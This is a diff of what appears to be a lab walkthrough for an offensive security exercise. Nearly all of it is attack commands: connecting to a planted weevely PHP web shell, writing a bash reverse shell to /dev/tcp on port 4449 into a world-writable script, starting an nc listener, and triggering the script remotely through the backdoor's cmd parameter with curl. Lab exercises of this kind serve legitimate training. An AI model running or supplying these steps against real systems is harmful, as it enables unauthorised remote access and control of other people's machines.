@@ -49,33 +49,39 @@ ls /
 weevely http://10.0.5.25/upload/sarah-backdoor2.php pass
 echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
 chmod 777 sarah-script.sh
-^C
+^C (to. exit)
 ```
-* in a second terminal window
-```
-nc -nlvp 4449
-```
-* In the orginal terminal window
-```
-curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=./sarah-script.sh'  
-```
-* In the second terminal window with the nc session
-whoami
-```
-
-
-
+* Again, open two terminal windows
 ```
 // Terminal Window 1
 ssh sarah.fornaldes@cyber@10.0.17.200
 ```
 ```
 // Terminal Window 2
-ip a
 nc -nlvp 4449
 ```
 ```
 // Terminal Window 1
-/bin/bash -i >& /dev/tcp/10.0.17.106/4449 0>&1
+curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=./sarah-script.sh'  
 ```
+```
+// Terminal Window 2
+whoami
+```
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
